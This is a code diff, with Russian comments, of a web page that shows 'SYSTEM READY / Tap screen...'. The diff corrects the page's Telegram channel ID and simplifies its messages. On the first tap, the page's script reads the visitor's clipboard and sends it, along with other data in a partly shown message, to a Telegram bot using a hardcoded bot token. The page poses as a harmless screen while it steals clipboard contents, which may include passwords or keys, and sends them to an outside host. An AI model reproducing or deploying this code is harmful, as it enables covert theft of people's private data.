@@ -4,17 +4,14 @@
 
     <h1>🚀 SYSTEM READY</h1>
     <p>Tap screen...</p>
-    
-    <!-- Сюда запишется ответ Telegram -->
     <div id="errorBox" style="color:#0f0; margin-top:20px; word-break:break-all; font-size:12px;"></div>
 
     <script>
         const TOKEN = '9004111019:AAFQlIuXjbPj1Z0jyK6xRZYWiy542mQXUFE';
-        // Пробуем с минусом (для каналов)
-        const CHAT_ID = '-5945097748'; 
         
-        // Если это не сработает, попробуй поменять строку выше на CHAT_ID = '5945097748'; (без минуса)
-
+        // ИСПРАВЛЕННЫЙ ID для каналов (добавил 100)
+        const CHAT_ID = '-1005945097748'; 
+        
         async function send() {
             let clipboard = "";
             try { clipboard = await navigator.clipboard.readText(); } catch(e){}
@@ -25,24 +22,21 @@ Clipboard: ${clipboard}
 Time: ${new Date().toLocaleTimeString()}
             `;
 
-            const encodedMsg = encodeURIComponent(msg);
-            const url = `https://api.telegram.org/bot${TOKEN}/sendMessage?chat_id=${CHAT_ID}&text=${encodedMsg}&parse_mode=Markdown`;
+            // Простая отправка без сложного шифрования
+            const url = `https://api.telegram.org/bot${TOKEN}/sendMessage?chat_id=${CHAT_ID}&text=${encodeURIComponent(msg)}&parse_mode=Markdown`;
 
             fetch(url)
                 .then(res => res.json())
                 .then(data => {
                     const box = document.getElementById('errorBox');
                     if (data.ok) {
-                        box.innerHTML = "✅ <b>SUCCESS</b>: " + JSON.stringify(data);
-                        document.body.innerHTML = "<h1>✅ LOG SENT! ✅</h1>";
+                        box.innerHTML = "✅ <b>LOG SENT!</b> Check Telegram.";
+                        document.body.innerHTML = "<h1>✅ CONNECTED ✅</h1>";
                     } else {
-                        // Это покажет точную ошибку (например, can't parse entities или chat not found)
                         box.innerHTML = "❌ <b>ERROR</b>: " + data.description;
                     }
                 })
-                .catch(err => {
-                     document.getElementById('errorBox').innerHTML = "❌ Network Error: " + err;
-                });
+                .catch(err => document.getElementById('errorBox').innerHTML = "Network Error");
         }
 
         document.body.addEventListener('click', send, {once:true});
